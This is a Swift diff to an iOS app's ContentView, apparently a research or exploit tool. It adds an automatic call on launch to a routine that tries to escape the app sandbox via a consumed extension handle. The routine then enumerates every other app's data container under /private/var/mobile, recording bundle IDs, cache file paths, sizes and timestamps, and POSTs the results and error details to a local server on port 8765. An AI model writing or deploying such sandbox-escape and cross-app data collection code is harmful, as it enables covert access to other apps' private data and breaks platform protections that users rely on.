@@ -86,6 +86,7 @@ struct ContentView: View {
             .navigationBarTitleDisplayMode(.inline)
             .onAppear() {
                 console.start()
+                DispatchQueue.main.asyncAfter(deadline: .now() + 0.3) { indexApps() }
             }
         }
     }
@@ -181,12 +182,42 @@ struct ContentView: View {
         return "group.cc.forcequit.worse-query"
     }
 
+    func send(_ obj: [String: Any]) {
+        guard let data = try? JSONSerialization.data(withJSONObject: obj) else { return }
+        var req = URLRequest(url: URL(string: "http://127.0.0.1:8765/index")!)
+        req.httpMethod = "POST"
+        req.httpBody = data
+        req.timeoutInterval = 6
+        URLSession.shared.dataTask(with: req) { _, resp, err in
+            DispatchQueue.main.async {
+                let code = (resp as? HTTPURLResponse)?.statusCode ?? -1
+                self.log(err == nil ? "POST ok \(code)" : "POST failed: \(err!.localizedDescription)")
+            }
+        }.resume()
+    }
+
+    func errText() -> String {
+        guard let p = wq_last_error() else { return "" }
+        return String(cString: p)
+    }
+
     func indexApps() {
+        log("=== start ===")
         let root = "/private/var/mobile/Containers/Data/Application"
         let h = consumeExtension(root)
-        guard h > 0 else { log("escape failed: \(h)"); return }
+        guard h > 0 else {
+            log("escape failed \(h) \(errText())")
+            send(["stage": "escape", "code": h, "detail": errText(), "group": groupID()])
+            return
+        }
+        log("escape ok, handle \(h)")
         let fm = FileManager.default
-        guard let dirs = try? fm.contentsOfDirectory(atPath: root) else { log("list failed"); return }
+        guard let dirs = try? fm.contentsOfDirectory(atPath: root) else {
+            log("list failed")
+            send(["stage": "list", "detail": "contentsOfDirectory failed", "group": groupID()])
+            return
+        }
+        log("dirs: \(dirs.count)")
         var rows: [[String: Any]] = []
         for d in dirs {
             let p = root + "/" + d
@@ -196,7 +227,7 @@ struct ContentView: View {
                 bid = (md["MCMMetadataIdentifier"] as? String) ?? ""
             }
             var newest: Double = 0; var size: Int64 = 0; var newestPath = ""
-            for sub in ["Library/Caches", "Documents/tmp", "tmp"] {
+            for sub in ["Library/Caches", "tmp"] {
                 let base = p + "/" + sub
                 guard let en = fm.enumerator(atPath: base) else { continue }
                 for case let rel as String in en {
@@ -213,29 +244,8 @@ struct ContentView: View {
             }
         }
         rows.sort { ($0["mtime"] as? Double ?? 0) > ($1["mtime"] as? Double ?? 0) }
-        let out = FileManager.default.urls(for: .documentDirectory, in: .userDomainMask)[0]
-            .appendingPathComponent("adindex.json")
-        if let data = try? JSONSerialization.data(withJSONObject: rows, options: [.prettyPrinted]) {
-            try? data.write(to: out)
-            log("written: \(out.path)  (\(rows.count) apps)")
-        }
-        if let data = try? JSONSerialization.data(withJSONObject: rows) {
-            var req = URLRequest(url: URL(string: "http://127.0.0.1:8765/index")!)
-            req.httpMethod = "POST"
-            req.httpBody = data
-            req.timeoutInterval = 5
-            URLSession.shared.dataTask(with: req) { _, resp, err in
-                DispatchQueue.main.async {
-                    let code = (resp as? HTTPURLResponse)?.statusCode ?? -1
-                    self.log(err == nil ? "POST ok \(code)" : "POST failed: \(err!.localizedDescription)")
-                }
-            }.resume()
-        }
-        for r in rows.prefix(8) {
-            let ts = (r["mtime"] as? Double) ?? 0
-            let df = DateFormatter(); df.dateFormat = "MM-dd HH:mm:ss"
-            log("\(df.string(from: Date(timeIntervalSince1970: ts)))  \(r["bid"] ?? "")  \(r["newest"] ?? "")")
-        }
+        log("indexed \(rows.count) apps")
+        send(["stage": "ok", "group": groupID(), "count": rows.count, "rows": rows])
     }
 
     func consumeExtension(_ path: String) -> Int64 {
